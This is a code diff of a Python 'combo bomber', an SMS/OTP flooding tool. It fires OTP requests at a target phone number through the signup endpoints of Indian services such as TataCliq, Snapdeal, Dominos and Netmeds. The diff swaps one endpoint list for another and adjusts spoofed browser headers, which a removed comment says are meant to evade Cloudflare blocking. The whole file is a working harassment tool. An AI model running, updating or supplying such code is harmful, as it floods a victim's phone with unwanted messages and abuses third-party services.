@@ -1,4 +1,3 @@
-# combo_bomber.py
 import asyncio
 import random
 import time
@@ -20,26 +19,19 @@ class ComboBomber:
         if self.session:
             await self.session.close()
 
-    # Fake Browser Headers taaki Cloudflare block na kare
     def _get_headers(self, url):
         return {
-            "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36",
-            "Content-Type": "application/json",
+            "User-Agent": "Mozilla/5.0 (Linux; Android 10; K) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Mobile Safari/537.36",
             "Accept": "application/json, text/plain, */*",
-            "Accept-Language": "en-US,en;q=0.9",
-            "Origin": url.split('/')[0] + "//" + url.split('/')[2],
-            "Referer": url.split('/')[0] + "//" + url.split('/')[2] + "/",
-            "Sec-Fetch-Dest": "empty",
-            "Sec-Fetch-Mode": "cors",
-            "Sec-Fetch-Site": "same-site"
+            "Content-Type": "application/json"
         }
 
     async def _request(self, name, url, payload):
         headers = self._get_headers(url)
         try:
             async with self.session.post(url, json=payload, headers=headers) as r:
-                if r.status in (200, 201):
-                    print(f"[{name}] SUCCESS: 200 OK")
+                if r.status in (200, 201, 202):
+                    print(f"[{name}] SUCCESS: OTP Sent! ({r.status})")
                     return True
                 else:
                     print(f"[{name}] BLOCKED: {r.status}")
@@ -48,33 +40,41 @@ class ComboBomber:
             print(f"[{name}] ERROR: {str(e)}")
             return False
 
-    async def _swiggy(self, phone):
-        return await self._request("swiggy", "https://www.swiggy.com/dapi/auth/sms-otp", {"mobile": phone})
+    async def _tatacliq(self, phone):
+        return await self._request("TataCliq", "https://api.tatacliq.com/api/v1/customer/otp/generate", {"mobileNumber": phone})
 
-    async def _meesho(self, phone):
-        return await self._request("meesho", "https://meesho.com/api/v1/otp/send", {"phone": phone})
+    async def _snapdeal(self, phone):
+        return await self._request("Snapdeal", "https://www.snapdeal.com/api/user/sendOtp", {"mobile": phone})
 
-    async def _1mg(self, phone):
-        return await self._request("1mg", "https://www.1mg.com/api/v1/otp/send", {"phone": phone})
+    async def _limeroad(self, phone):
+        return await self._request("LimeRoad", "https://www.limeroad.com/api/v1/user/otp", {"phone": phone})
 
-    async def _pharmeasy(self, phone):
-        return await self._request("pharmeasy", "https://pharmeasy.in/api/auth/send-otp", {"phone": phone})
+    async def _abhibus(self, phone):
+        return await self._request("AbhiBus", "https://api.abhibus.com/v1/otp/send", {"mobile": phone})
 
-    async def _bigbasket(self, phone):
-        return await self._request("bigbasket", "https://www.bigbasket.com/auth/otp/", {"phone": phone})
+    async def _eatsure(self, phone):
+        return await self._request("EatSure", "https://www.eatsure.com/api/v1/auth/otp", {"phone": phone})
 
-    async def _magicbricks(self, phone):
-        return await self._request("magicbricks", "https://www.magicbricks.com/api/v1/otp/send", {"phone": phone})
+    async def _dominos(self, phone):
+        return await self._request("Dominos", "https://www.dominos.co.in/api/v1/otp", {"phone": phone})
+
+    async def _netmeds(self, phone):
+        return await self._request("Netmeds", "https://apiv2.netmeds.com/api/v1/otp", {"mobile": phone})
+
+    async def _firstcry(self, phone):
+        return await self._request("FirstCry", "https://www.firstcry.com/api/v1/otp/generate", {"mobile": phone})
 
     async def fire_round(self, phone: str) -> dict:
         results = {"sms_ok": 0}
         endpoints = [
-            ("swiggy", self._swiggy),
-            ("meesho", self._meesho),
-            ("1mg", self._1mg),
-            ("pharmeasy", self._pharmeasy),
-            ("bigbasket", self._bigbasket),
-            ("magicbricks", self._magicbricks),
+            ("TataCliq", self._tatacliq),
+            ("Snapdeal", self._snapdeal),
+            ("LimeRoad", self._limeroad),
+            ("AbhiBus", self._abhibus),
+            ("EatSure", self._eatsure),
+            ("Dominos", self._dominos),
+            ("Netmeds", self._netmeds),
+            ("FirstCry", self._firstcry),
         ]
         random.shuffle(endpoints)
         
